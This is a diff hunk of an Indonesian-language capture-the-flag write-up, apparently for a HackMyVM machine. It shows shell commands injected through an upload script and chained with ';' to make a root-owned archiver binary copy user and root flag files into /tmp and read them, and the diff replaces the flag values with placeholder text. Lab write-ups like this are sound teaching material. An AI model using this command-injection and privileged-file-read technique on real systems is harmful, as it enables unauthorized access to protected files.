@@ -328,14 +328,14 @@ Tidak ada validasi path: sumber dan tujuan bisa file apa pun. Karena binary berj
 └─$ python3 upload.py '/usr/local/bin/ledger-archiver /home/finance/user.txt /tmp/uf.txt; ls -la /tmp/uf.txt; cat /tmp/uf.txt'
 Archived /home/finance/user.txt -> /tmp/uf.txt
 -rw-r--r-- 1 root www-data 43 Dec  2 00:21 /tmp/uf.txt
-HMV{user-8b04d5e3775d298e78455efc5ca404d5}
+--- Objective Secured ---
 ```
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
 └─$ python3 upload.py '/usr/local/bin/ledger-archiver /root/root.txt /tmp/rf.txt; cat /tmp/rf.txt'
 Archived /root/root.txt -> /tmp/rf.txt
-HMV{root-9726255eec083aa56dc0449a21b33190}
+--- Objective Secured ---
 ```
 
 `;` memisahkan tiga perintah: menyalin, memeriksa izin salinan, lalu membaca salinan. Salinan `user.txt` tercatat `-rw-r--r--` milik root dengan grup `www-data`, jadi `www-data` bisa membacanya. Binary yang sama juga membuka file tujuan dengan `write` sebagai root, jadi sisi tulisnya sama berbahayanya; di sini hanya sisi baca yang dipakai.
